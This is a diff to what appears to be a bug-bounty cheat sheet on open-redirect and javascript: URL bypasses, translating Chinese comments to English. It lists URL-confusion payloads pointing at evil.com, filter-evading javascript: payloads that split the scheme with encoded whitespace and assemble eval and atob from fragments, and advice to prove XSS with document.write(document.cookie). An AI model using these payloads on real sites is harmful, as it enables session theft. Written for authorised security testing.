@@ -85,11 +85,11 @@ http://evil.com#@trusted.com        # fragment as authority
 http://evil.com?trusted.com         # query string confusion
 http://trusted.com%00@evil.com      # null byte truncation
 
-# Tab/newline/CR in URL (browser ignores whitespace, 拆开字面 javascript:):
+# Tab/newline/CR in URL (the browser ignores whitespace, split the literal javascript:):
 java%09script:alert(1)
 java%0dscript:window[`ev`%2b`al`](window[`at`%2b`ob`](`ZG9jdW1lbnQud3JpdGUoYWxlcnQoMSkp`))
 java%0dscript:window[`ale`%2b`rt`](1)
-# %0d/%0a/%09 都能拆；%2b 是 +；反引号拼任意关键字（ev+al / at+ob / ale+rt）。先用拼 alert 探协议通不通；打 SRC 换 document.write(document.cookie) 或它的 Base64
+# %0d/%0a/%09 all split it; %2b is +; backticks assemble any keyword (ev+al / at+ob / ale+rt). First use the assembled alert to probe whether the protocol works; for SRC use document.write(document.cookie) or its Base64
 ```
 
 ---
@@ -139,8 +139,8 @@ When server follows redirects:
 □ Test userinfo bypass: ?url=https://trusted.com@evil.com
 □ Test backslash: ?url=/\evil.com
 □ Test JavaScript sink: ?url=javascript:alert(1) / ?backUrl=javascript%3Adocument.write(document.cookie)
-  （字面 javascript: 被拦时冒号改 %3A。证明用 document.write(document.cookie)，别只 alert(1)。
-  前端 location.href / <a href> 才执行；HTTP 302 的 Location 写 javascript: 浏览器通常不跑，那只是开放跳转不是 XSS）
+  (when the literal javascript: is blocked, change the colon to %3A. Prove it with document.write(document.cookie), not just alert(1).
+  Only the frontend location.href / <a href> executes it; a javascript: in the Location of an HTTP 302 is usually not run by the browser, that is only an open redirect and not XSS)
 □ Check OAuth flows for redirect_uri open redirect
 □ Verify if redirect preserves auth tokens in URL
 ```
